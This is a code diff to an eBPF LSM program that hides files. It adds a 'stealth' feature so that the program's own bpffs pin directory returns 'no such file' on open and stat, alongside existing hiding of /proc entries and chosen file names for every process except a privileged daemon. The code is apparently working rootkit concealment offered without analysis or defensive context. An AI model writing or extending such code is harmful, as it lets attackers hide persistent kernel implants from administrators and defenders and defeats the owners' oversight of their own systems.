@@ -27,6 +27,18 @@ struct {
 	__type(value, __u8);
 } names SEC(".maps");
 
+struct lsm_pin_path {
+	char s[64];
+};
+
+/* path prefix of the bpffs pin directory (stealth: hide pins) */
+struct {
+	__uint(type, BPF_MAP_TYPE_ARRAY);
+	__uint(max_entries, 1);
+	__type(key, __u32);
+	__type(value, struct lsm_pin_path);
+} pinpath SEC(".maps");
+
 /* 0 file_open, 1 dpfail, 2 dpok, 3 denied, 4 getattr, 5 gdpfail, 6 gdpok,
  * 7 gdenied, 8 name_open, 9 name_getattr */
 struct {
@@ -122,6 +134,30 @@ static __always_inline int hidden_basename(const char *path)
 	return h && bpf_map_lookup_elem(&names, &h);
 }
 
+static __always_inline int match_pin_path(const char *path)
+{
+	__u32 k = 0;
+	struct lsm_pin_path *pp = bpf_map_lookup_elem(&pinpath, &k);
+	int matched = 1, i;
+
+	if (!pp || pp->s[0] != '/')
+		return 0;
+#pragma unroll
+	for (i = 0; i < 63; i++) {
+		unsigned char c = (unsigned char)pp->s[i];
+
+		if (!c)
+			break;
+		if ((unsigned char)path[i] != c) {
+			matched = 0;
+			break;
+		}
+	}
+	if (!matched)
+		return 0;
+	return path[i] == 0 || path[i] == '/';
+}
+
 static __always_inline int is_daemon(void)
 {
 	__u32 k2 = 2;
@@ -150,6 +186,10 @@ int BPF_PROG(hide_file_open, struct file *file)
 		bump(3, 1);
 		return -2; /* -ENOENT */
 	}
+	if (match_pin_path(path)) {
+		bump(3, 1);
+		return -2;
+	}
 	if (hidden_basename(path)) {
 		bump(8, 1);
 		return -2;
@@ -175,6 +215,10 @@ int BPF_PROG(hide_inode_getattr, const struct path *path)
 	if (match_proc_path(buf)) {
 		bump(7, 1);
 		return -2; /* -ENOENT */
+	}
+	if (match_pin_path(buf)) {
+		bump(7, 1);
+		return -2;
 	}
 	if (hidden_basename(buf)) {
 		bump(9, 1);
